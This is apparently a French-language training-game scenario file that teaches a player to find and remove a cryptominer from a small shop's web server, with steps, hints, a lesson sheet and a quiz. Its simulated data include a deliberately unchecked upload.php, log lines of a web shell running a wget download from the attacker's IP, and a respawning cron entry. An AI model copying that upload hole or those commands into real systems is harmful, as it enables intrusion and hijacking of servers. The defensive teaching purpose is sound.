@@ -1,0 +1,374 @@
+{
+  "id": "002",
+  "title": "Site de Sara très lent",
+  "reward": 600,
+  "timeLimitMinutes": 15,
+  "signature": "Sara",
+  "ticket": {
+    "from": "sara@boutique-argane.ma (gérante)",
+    "priority": "HAUTE",
+    "subject": "Mon site est devenu super lent !",
+    "body": [
+      "\"Bonjour, depuis hier mon site de vente d'huile d'argan est TRÈS lent.",
+      " Les clients se plaignent, certains n'arrivent même plus à payer.",
+      " Mon hébergeur dit que le processeur est à 100 % tout le temps. Au secours !\""
+    ]
+  },
+  "role": [
+    "TON RÔLE : tu es connecté (root) au serveur web-boutique qui héberge le site de Sara.",
+    "TON BUT  : trouver ce qui mange le processeur, l'arrêter POUR DE BON, et comprendre comment il est arrivé."
+  ],
+  "machine": {
+    "hostname": "web-boutique",
+    "users": [
+      {
+        "name": "root",
+        "password": "Rt!8kLm#29qWz"
+      },
+      {
+        "name": "sara",
+        "password": "Argane-Sara-2025!"
+      }
+    ],
+    "files": [
+      {
+        "name": "/var/www/index.html",
+        "lines": [
+          "<html><head><title>Boutique Argane</title></head>",
+          "<body><h1>Huile d'argan bio d'Essaouira</h1></body></html>"
+        ]
+      },
+      {
+        "name": "/var/www/upload.php",
+        "lines": [
+          "<?php // page pour envoyer les photos des produits",
+          "move_uploaded_file($_FILES['f']['tmp_name'], 'uploads/' . $_FILES['f']['name']);",
+          "// ATTENTION : aucun contrôle du type de fichier !"
+        ]
+      },
+      {
+        "name": "/tmp/.kworkerd",
+        "lines": [
+          "ELF  (fichier binaire illisible)",
+          "...xmrig 6.21 ...",
+          "...pool.minexmr.example:4444 ...",
+          "...wallet 4A9x...pirate..."
+        ]
+      },
+      {
+        "name": "/usr/bin/backup.sh",
+        "lines": [
+          "#!/bin/bash",
+          "# sauvegarde du site chaque nuit",
+          "tar czf /backup/site.tgz /var/www"
+        ]
+      },
+      {
+        "name": "access.log",
+        "lines": [
+          "24/Nov 10:02:11 81.192.4.20 \"GET / HTTP/1.1\" 200",
+          "24/Nov 10:02:12 81.192.4.20 \"GET /produits HTTP/1.1\" 200",
+          "24/Nov 10:15:40 105.66.3.18 \"GET /panier HTTP/1.1\" 200",
+          "24/Nov 23:47:02 45.83.12.9 \"GET /upload.php HTTP/1.1\" 200",
+          "24/Nov 23:47:09 45.83.12.9 \"POST /upload.php (fichier: shell.php) HTTP/1.1\" 200",
+          "24/Nov 23:47:15 45.83.12.9 \"GET /uploads/shell.php?cmd=id HTTP/1.1\" 200",
+          "24/Nov 23:47:31 45.83.12.9 \"GET /uploads/shell.php?cmd=wget http://45.83.12.9/kworkerd -O /tmp/.kworkerd HTTP/1.1\" 200",
+          "24/Nov 23:47:40 45.83.12.9 \"GET /uploads/shell.php?cmd=crontab (ajout /tmp/.kworkerd) HTTP/1.1\" 200",
+          "25/Nov 09:12:55 81.192.4.20 \"GET / HTTP/1.1\" 504 (trop lent)",
+          "25/Nov 09:13:30 196.200.7.44 \"GET /paiement HTTP/1.1\" 504 (trop lent)"
+        ]
+      }
+    ],
+    "permissions": [
+      {
+        "file": "/tmp/.kworkerd",
+        "mode": "755",
+        "owner": "www-data"
+      }
+    ],
+    "processes": [
+      {
+        "pid": 1,
+        "user": "root",
+        "cpu": 0.1,
+        "command": "/sbin/init",
+        "essential": true
+      },
+      {
+        "pid": 312,
+        "user": "root",
+        "cpu": 0.2,
+        "command": "sshd",
+        "essential": true
+      },
+      {
+        "pid": 420,
+        "user": "root",
+        "cpu": 0.0,
+        "command": "cron",
+        "essential": true
+      },
+      {
+        "pid": 877,
+        "user": "www-data",
+        "cpu": 1.4,
+        "command": "nginx: worker process",
+        "essential": true
+      },
+      {
+        "pid": 902,
+        "user": "mysql",
+        "cpu": 2.1,
+        "command": "mysqld",
+        "essential": true
+      },
+      {
+        "pid": 4242,
+        "user": "www-data",
+        "cpu": 97.8,
+        "command": "/tmp/.kworkerd -o pool.minexmr.example:4444",
+        "respawnCron": ".kworkerd",
+        "respawnFile": "/tmp/.kworkerd"
+      }
+    ],
+    "cron": [
+      "0 3 * * *   /usr/bin/backup.sh",
+      "* * * * *   /tmp/.kworkerd -o pool.minexmr.example:4444 >/dev/null 2>&1"
+    ]
+  },
+  "objectives": [
+    {
+      "id": "miner",
+      "label": "malware arrêté",
+      "type": "processKilled",
+      "process": ".kworkerd"
+    },
+    {
+      "id": "cron",
+      "label": "relance auto supprimée",
+      "type": "cronRemoved",
+      "contains": ".kworkerd"
+    },
+    {
+      "id": "file",
+      "label": "fichier supprimé",
+      "type": "fileDeleted",
+      "file": "/tmp/.kworkerd"
+    },
+    {
+      "id": "ip",
+      "label": "serveur du pirate bloqué",
+      "type": "ipBlocked",
+      "ip": "45.83.12.9"
+    }
+  ],
+  "warnings": [
+    {
+      "when": "processKilled",
+      "value": "nginx",
+      "message": [
+        "ATTENTION : nginx, c'est le SITE WEB de Sara ! Le couper = plus aucun client.",
+        "Ne tue que le programme suspect que tu as identifié."
+      ]
+    },
+    {
+      "when": "processKilled",
+      "value": "mysqld",
+      "message": [
+        "ATTENTION : mysqld, c'est la BASE DE DONNÉES (commandes, clients). Il ne faut pas l'arrêter."
+      ]
+    },
+    {
+      "when": "processKilled",
+      "value": "sshd",
+      "message": [
+        "ATTENTION : sshd, c'est ce qui te permet d'être connecté ! En vrai, tu te serais coupé toi-même."
+      ]
+    },
+    {
+      "when": "fileDeleted",
+      "value": "/var/www/index.html",
+      "message": [
+        "Oups ! Tu as supprimé la page d'accueil du site de Sara. Heureusement, backup.sh fait une sauvegarde chaque nuit..."
+      ]
+    },
+    {
+      "when": "ipBlocked",
+      "value": "81.192.4.20",
+      "message": [
+        "Attention : 81.192.4.20 est un CLIENT normal de la boutique (il regarde les produits). Débloque-le :  ufw allow 81.192.4.20"
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "title": "Voir les programmes",
+      "instruction": "Tape  top  pour voir les programmes, du plus gourmand au moins gourmand.",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "ps"
+      },
+      "explanation": [
+        "[OK] Regarde la 1re ligne : /tmp/.kworkerd utilise 97.8 % du processeur !",
+        "     Son nom imite 'kworker' (un vrai programme de Linux) pour passer inaperçu,",
+        "     mais il est dans /tmp et son nom commence par un point = fichier CACHÉ. Très suspect.",
+        "     C'est un CRYPTOMINER : il fabrique de la cryptomonnaie pour le pirate avec le serveur de Sara."
+      ],
+      "hints": [
+        "Il existe une commande qui liste les programmes en cours, triés par processeur.",
+        "Elle a 3 lettres et commence par t.",
+        "Tape exactement :  top"
+      ]
+    },
+    {
+      "title": "Arrêter le malware",
+      "instruction": "Arrête le programme suspect avec son PID :  kill 4242",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "miner"
+      },
+      "explanation": [
+        "[OK] Le programme est arrêté. Le processeur respire... pour l'instant.",
+        "     Attends : un malware sérieux prévoit souvent de revenir tout seul."
+      ],
+      "hints": [
+        "kill arrête un programme grâce à son numéro (PID), visible dans top.",
+        "Le PID du programme /tmp/.kworkerd est 4242.",
+        "Tape exactement :  kill 4242"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Trouver ce qui le relance",
+      "instruction": "Regarde les tâches planifiées :  crontab -l",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "crontab"
+      },
+      "explanation": [
+        "[OK] Ligne 2 : '* * * * *' veut dire CHAQUE MINUTE. Le serveur relance /tmp/.kworkerd tout seul !",
+        "     C'est la PERSISTANCE : même arrêté, le malware revient. Il faut supprimer cette tâche."
+      ],
+      "hints": [
+        "Les tâches automatiques de Linux s'appellent 'cron'.",
+        "La commande crontab avec l'option -l (comme 'liste') les affiche.",
+        "Tape exactement :  crontab -l"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Supprimer la tâche",
+      "instruction": "Supprime la tâche pirate (la n°2) :  crontab -d 2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "cron"
+      },
+      "explanation": [
+        "[OK] La tâche pirate est supprimée. Plus de relance automatique.",
+        "     (La tâche n°1, backup.sh, est la sauvegarde normale du site : on la garde !)"
+      ],
+      "hints": [
+        "Une seule des deux tâches est pirate : celle qui lance /tmp/.kworkerd.",
+        "Elle porte le numéro 2 dans la liste.",
+        "Tape exactement :  crontab -d 2"
+      ]
+    },
+    {
+      "title": "Supprimer le fichier",
+      "instruction": "Supprime le fichier du malware :  rm /tmp/.kworkerd",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "file"
+      },
+      "explanation": [
+        "[OK] Le fichier du malware est supprimé. Même si une autre tâche existait, il n'y a plus rien à lancer."
+      ],
+      "hints": [
+        "Le programme est un fichier rangé dans /tmp.",
+        "La commande rm supprime un fichier.",
+        "Tape exactement :  rm /tmp/.kworkerd"
+      ]
+    },
+    {
+      "title": "Comprendre l'entrée",
+      "instruction": "Cherche comment il est arrivé :  grep kworkerd access.log",
+      "doneWhen": {
+        "type": "grepFound",
+        "file": "access.log",
+        "mustContain": [
+          "wget"
+        ]
+      },
+      "explanation": [
+        "[OK] L'histoire complète : l'IP 45.83.12.9 a envoyé un fichier 'shell.php' par la page upload.php",
+        "     (qui ne vérifie pas le type de fichier), puis a utilisé ce shell pour télécharger le malware (wget).",
+        "     45.83.12.9 est donc le serveur du pirate."
+      ],
+      "hints": [
+        "access.log est le journal du site web : chaque visite y est notée.",
+        "Cherche le nom du malware dans ce journal avec grep.",
+        "Tape exactement :  grep kworkerd access.log"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Bloquer le pirate",
+      "instruction": "Bloque le serveur du pirate :  ufw deny 45.83.12.9",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "ip"
+      },
+      "explanation": [
+        "[OK] Le serveur du pirate est bloqué."
+      ],
+      "hints": [
+        "Le pare-feu s'appelle ufw.",
+        "L'IP du pirate est celle qui a envoyé shell.php : 45.83.12.9",
+        "Tape exactement :  ufw deny 45.83.12.9"
+      ]
+    }
+  ],
+  "lesson": [
+    "FICHE DE COURS : CRYPTOMINER ET PERSISTANCE",
+    "",
+    "1. SYMPTÔME : serveur très lent, un programme inconnu à presque 100 % de CPU (commande top).",
+    "2. ARRÊTER ne suffit pas : le pirate laisse une PERSISTANCE (ici une tâche cron chaque minute).",
+    "3. NETTOYER TOUT : la tâche (crontab), le fichier (rm), puis bloquer le serveur du pirate (ufw).",
+    "4. LA CAUSE : une page d'upload qui accepte n'importe quel fichier. Un vrai correctif = n'accepter",
+    "   que des images, et ne jamais exécuter les fichiers envoyés.",
+    "",
+    "Conseil pro : après une attaque, change aussi les mots de passe et surveille le serveur quelques jours."
+  ],
+  "quiz": [
+    {
+      "question": "Un programme inconnu à 98 % de CPU qui fait ramer le serveur, c'est souvent :",
+      "choices": [
+        "un cryptominer",
+        "une mise à jour Windows",
+        "un bug de l'écran"
+      ],
+      "answer": 0,
+      "explanation": "Il utilise le processeur de la victime pour fabriquer de la cryptomonnaie."
+    },
+    {
+      "question": "Pourquoi le malware revenait-il après kill ?",
+      "choices": [
+        "le serveur était en panne",
+        "une tâche cron le relançait chaque minute",
+        "kill ne marche jamais"
+      ],
+      "answer": 1,
+      "explanation": "C'est la PERSISTANCE : il faut supprimer la tâche ET le fichier."
+    },
+    {
+      "question": "Comment le pirate est-il entré ?",
+      "choices": [
+        "par une page d'upload qui acceptait n'importe quel fichier",
+        "par le Wi-Fi de Sara",
+        "grâce à un virus sur clé USB"
+      ],
+      "answer": 0,
+      "explanation": "upload.php ne vérifiait pas le type de fichier : il a envoyé shell.php."
+    }
+  ]
+}
